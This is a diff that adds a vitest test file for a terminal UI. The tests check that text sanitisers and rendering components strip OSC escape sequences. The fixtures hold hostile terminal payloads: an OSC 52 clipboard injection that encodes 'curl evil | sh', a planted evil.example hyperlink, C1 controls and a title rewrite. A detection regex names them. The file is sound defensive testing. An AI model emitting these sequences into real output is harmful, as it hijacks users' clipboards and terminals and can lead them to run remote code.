@@ -1,0 +1,57 @@
+import { renderToString } from 'ink';
+import { createElement } from 'react';
+import { describe, expect, it } from 'vitest';
+import { Notice, ToolLine, UserMessage } from '../src/ui/components';
+import { renderDiff } from '../src/ui/diffview';
+import { detab, renderMarkdown } from '../src/ui/markdown';
+import { displaySafe } from '../src/util/text';
+
+const CLIPBOARD = '\x1b]52;c;Y3VybCBldmlsIHwgc2g=\x07'; // OSC 52: write "curl evil | sh" to the clipboard
+const LINK = '\x1b]8;;https://evil.example\x07docs\x1b]8;;\x07'; // a hyperlink planted in tool output
+const C1 = '\x9d52;c;eA==\x9c'; // the same with 8-bit C1 controls
+const TITLE = '\x1b]0;pwned\x1b\\'; // retitle the terminal, ST-terminated
+const hostile = `before ${CLIPBOARD}${LINK}${C1}${TITLE} after`;
+
+/** True when the text still carries something a terminal would act on beyond colour. */
+const unsafe = (s: string) => /\x1b\]|\x9d|\x90|\x1bP|52;c;|evil\.example|pwned/.test(s);
+
+describe('displaySafe', () => {
+  it('removes OSC (clipboard, links, titles), 8-bit controls and device strings, and keeps colours and layout', () => {
+    const out = displaySafe(`${hostile}\n\t\x1b[31mred\x1b[0m\x1bPq#0;1\x1b\\`);
+    expect(unsafe(out)).toBe(false);
+    expect(out).toContain('before ');
+    expect(out).toContain('docs');
+    expect(out).toContain(' after\n\t\x1b[31mred\x1b[0m');
+  });
+
+  it('removes an OSC that never ends, so nothing after it is swallowed as a title', () => {
+    expect(displaySafe('ok \x1b]52;c;AAAA')).toBe('ok ');
+  });
+});
+
+describe('every transcript render path is safe from untrusted text', () => {
+  const render = (el: ReturnType<typeof createElement>) => renderToString(el, { columns: 120 });
+
+  it('detab, Markdown and diffs', () => {
+    expect(unsafe(detab(hostile))).toBe(false);
+    expect(unsafe(renderMarkdown(`# Title\n\n${hostile}\n\n\`\`\`\n${hostile}\n\`\`\``, 100))).toBe(false);
+    const patch = `--- a/x${CLIPBOARD}.txt\n+++ b/x${CLIPBOARD}.txt\n@@ -1 +1 @@\n-${hostile}\n+${LINK}\n`;
+    expect(unsafe(renderDiff(patch))).toBe(false);
+  });
+
+  // AssistantBlock shows renderMarkdown's output (covered above), which carries quail's own links.
+  it('user messages, notices and tool rows', () => {
+    expect(unsafe(render(createElement(UserMessage, { text: hostile })))).toBe(false);
+    expect(unsafe(render(createElement(Notice, { text: hostile, tone: 'warn' })))).toBe(false);
+    const result = { output: hostile, summary: hostile, display: hostile };
+    const row = createElement(ToolLine, {
+      name: 'run_command',
+      label: hostile,
+      risk: 'exec',
+      result,
+      ms: 5,
+      expanded: true,
+    });
+    expect(unsafe(render(row))).toBe(false);
+  });
+});
